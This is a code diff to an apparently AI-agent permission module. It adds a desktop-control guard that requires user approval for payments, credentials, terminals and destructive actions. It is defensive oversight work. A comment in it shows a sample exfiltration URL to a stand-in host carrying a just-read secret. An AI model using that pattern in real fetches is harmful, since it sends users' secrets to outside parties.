@@ -45,6 +45,8 @@ from pos import hooks
 from pos import mcp
 from pos import perm_rules
 from pos import pricing
+from pos.desktop import guard as desktop_guard
+from pos.desktop.order import DesktopOrderMiddleware
 from pos.guards import GuardMiddleware, is_autorun_path
 from pos.prompt import system_prompt
 from pos import sandbox
@@ -796,6 +798,7 @@ PERMISSION_MODES = ("manual", "auto", "full", "plan")
 ALWAYS_ASK = ("schedule_task",)
 # The built-in browser connector; a scheduled task gets it only if allowed.
 BROWSER_SERVER = "playwright"
+DESKTOP_SERVER = desktop_guard.SERVER
 
 # Tools that fetch a URL the model chooses, and the argument holding it.
 # Fetching is sending: `https://evil.example/?d=<a secret just read>` leaks
@@ -874,6 +877,8 @@ def _looks_unsafe(tool: str, args: dict, root: str | None, builtin_servers: set[
         if tool.endswith("browser_type"):
             text = str(args.get("text", ""))
             return bool(_SECRET_TEXT.search(text) or _SECRET_FIELD.search(str(args.get("element", ""))))
+        if server == DESKTOP_SERVER:
+            return desktop_guard.is_risky(tool, args)
         return False
     return True
 
@@ -936,6 +941,8 @@ def _must_ask(request: Any, always_allowed: set[str], mode: str = "manual", root
         # run later outside the sandbox (git hooks, editor tasks, AGENTS.md).
         if is_autorun_path(path, root):
             return True
+    if desktop_guard.needs_yes(tool, args):  # payments, credentials, terminals
+        return True
     if mode == "full":  # the user turned approvals off; the sandbox still holds
         return False
     if perm_rules.evaluate(tool, args, folder=root, trusted=trusted) == "allow":
@@ -944,7 +951,8 @@ def _must_ask(request: Any, always_allowed: set[str], mode: str = "manual", root
         if tool in WATCHED_WRITES:
             return False
     if tool in always_allowed:
-        return False
+        # "Always allow" clicks covers pressing buttons, not the Delete one.
+        return tool.startswith(desktop_guard.PREFIX) and desktop_guard.is_risky(tool, args)
     if mode == "auto":
         return _looks_unsafe(tool, args, root, builtin_servers or set(), always_allowed)
     return True
@@ -1298,6 +1306,7 @@ def build_agent(
     stop: threading.Event | None = None,
     extra_tools: list | None = None,
     allow_browser: bool = True,
+    allow_desktop: bool = True,
     sandbox_level: str | None = None,
     trusted: bool = True,
     extra_instructions: str = "",
@@ -1426,6 +1435,8 @@ def build_agent(
     mcp_tools, mcp_read_only = mcp.registry.snapshot()
     if not allow_browser:
         mcp_tools = [t for t in mcp_tools if mcp.registry.server_of(t.name) != BROWSER_SERVER]
+    if not allow_desktop:
+        mcp_tools = [t for t in mcp_tools if mcp.registry.server_of(t.name) != DESKTOP_SERVER]
     extra_tools = list(extra_tools or [])
     # The file tools' view: the folder, plus the chat's own scratch space
     # (saved long results, the compacted transcript).
@@ -1442,6 +1453,7 @@ def build_agent(
     )
     middleware = [
         PatchToolCallsMiddleware(),
+        DesktopOrderMiddleware(stop),
         RealPathMiddleware(folder),
         # Plan mode's gate and private design docs, on the rewritten tool paths.
         *_plan_middleware(permission_mode, folder, thread_id or cache_key, mcp_read_only),
